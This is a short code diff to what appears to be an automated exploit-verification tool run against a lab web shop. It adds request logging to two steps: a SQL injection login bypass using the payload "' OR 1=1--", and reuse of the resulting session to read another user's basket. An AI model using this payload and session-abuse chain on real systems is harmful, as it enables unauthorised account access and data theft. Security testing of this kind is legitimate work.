@@ -74,6 +74,7 @@ def build_offline_chain(base_url: str) -> ChainPlanner:
                      json={"email": "' OR 1=1--", "password": "x"})
         ok = '"token"' in r.text
         return VerifyResult(
+            details={"request": 'POST /rest/user/login {"email": "\' OR 1=1--", "password": "x"}'},
             verified=ok, method="boolean_diff",
             evidence="SQLi login bypass returned a session token." if ok
                      else "login did not return a token"), "offline-session"
@@ -82,6 +83,7 @@ def build_offline_chain(base_url: str) -> ChainPlanner:
         r = lab.get(f"{base_url}/rest/basket/2")
         ok = BASKET_SECRET in r.text
         return VerifyResult(
+            details={"request": "GET /rest/basket/2"},
             verified=ok, method="two_account_compare",
             evidence="Used the stolen session to read another user's basket." if ok
                      else "could not read the basket"), None
